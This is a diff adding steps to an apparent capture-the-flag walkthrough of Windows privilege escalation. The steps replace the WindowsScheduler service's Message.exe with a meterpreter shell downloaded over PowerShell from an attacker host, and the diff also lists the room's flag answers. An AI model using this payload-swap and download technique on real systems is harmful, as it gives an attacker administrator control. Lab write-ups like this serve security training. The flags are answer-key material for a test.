@@ -52,6 +52,34 @@ Get a winPEAS.exe and upload it to the target and run it using the initial shell
 
 **WindowsScheduler**
 
+## What is the name of the binary you're supposed to exploit? 
+In the results of winPEAS check for the section "Services Information - Interesting Services". Two of the services stand out. Use searchsploit on the services and we discover that there is information for the Windowsscheduler. In the reverse-shell move into "C:\Program Files (x86)\SystemScheduler\Events" check the textfile in the directory and you will see that the Event started was "Message.exe".
+
+**Message.exe**
+
+## What is the user flag (on Jeffs Desktop)?
+Stop the meterpreter-shell. In the initial reverse-shell move to "C:\Program Files (x86)\SystemScheduler" and rename the "message.exe" by running `rename "message.exe" "message.bak"` and download the meterpreter-shell by running `powershell -c wget "http://IP:PORT/shell.exe" -oufile "message.exe"`. Start the meterpreter-handler again and you get a new shell now as the administrator.
+Change the directory to "C:\Users\jeff\Desktop" and run `cat user.txt` to get the flag.
+
+**759bd8af507517bcfaede78a21a73e39**
+
+## What is the root flag?
+Move the shell to "C:\Users\Administrator\Desktop" and run `cat root.txt` to get the final flag.
+
+**7e13d97f05f7ceb9881a3eb3d78d3e72**
+
+# Privilege Escalation Without Metasploit
+##  Now we can generate a more stable shell using msfvenom, instead of using a meterpreter, This time let's set our payload to windows/shell_reverse_tcp
+
+**No answer needed**
+
+## After generating our payload we need to pull this onto the box using powershell.
+**No answer needed**
+
+## Using winPeas, what was the Original Install time? (This is date and time)
+Instead of using winPeas just run `systeminfo`
+
+**8/3/2019, 10:43:23 AM**
 
 
 
